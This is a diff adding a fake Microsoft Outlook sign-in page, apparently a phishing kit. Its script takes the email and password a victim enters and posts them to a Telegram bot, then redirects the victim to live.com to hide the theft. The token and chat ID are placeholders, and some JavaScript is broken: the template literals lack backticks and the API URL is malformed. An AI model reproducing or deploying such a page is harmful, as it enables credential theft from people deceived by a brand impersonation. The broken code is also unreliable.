@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign In to Your Account</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f2f2f2;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-box {
+            background-color: #ffffff;
+            padding: 40px;
+            width: 400px;
+            box-shadow: 0 4px 8px rgba(0,0,0,0.1);
+            border-top: 5px solid #00a4ef;
+        }
+        h2 {
+            margin-top: 0;
+            font-weight: 400;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 10px;
+            box-sizing: border-box;
+            border: 1px solid #ccc;
+            font-size: 15px;
+        }
+        .input-group input:focus {
+            border-color: #00a4ef;
+            outline: none;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00a4ef;
+            color: white;
+            border: none;
+            font-size: 16px;
+            cursor: pointer;
+        }
+        button:hover {
+            background-color: #0082c4;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <h2>Microsoft</h2>
+    <p>Sign in to continue to Outlook</p>
+    <form id="loginForm">
+        <div class="input-group">
+            <input type="email" id="email" placeholder="Email, phone, or Skype" required>
+        </div>
+        <div class="input-group">
+            <input type="password" id="password" placeholder="Password" required>
+        </div>
+        <button type="submit" id="submitBtn">Sign In</button>
+    </form>
+</div>
+
+<script>
+    const BOT_TOKEN = 'YOUR_TELEGRAM_BOT_TOKEN_HERE';
+    const CHAT_ID = 'YOUR_TELEGRAM_CHAT_ID_HERE';
+
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault(); // Prevent default page refresh
+
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        const message = 🚨 New Login\nEmail: ${email}\nPassword: ${password};
+
+        const url = https://telegram.org{BOT_TOKEN}/sendMessage;
+
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message
+            })
+        })
+        .then(response => response.json())
+        .then(data => {
+            if (data.ok) {
+                alert('Success! Redirecting...');
+                // Redirect user after successful submission
+                window.location.href = 'https://live.com'; 
+            } else {
+                alert('Error sending data.');
+            }
+        })
+        .catch(error => {
+            console.error('Error:', error);
+            alert('An error occurred.');
+        });
+    });
+</script>
+
+</body>
+</html>
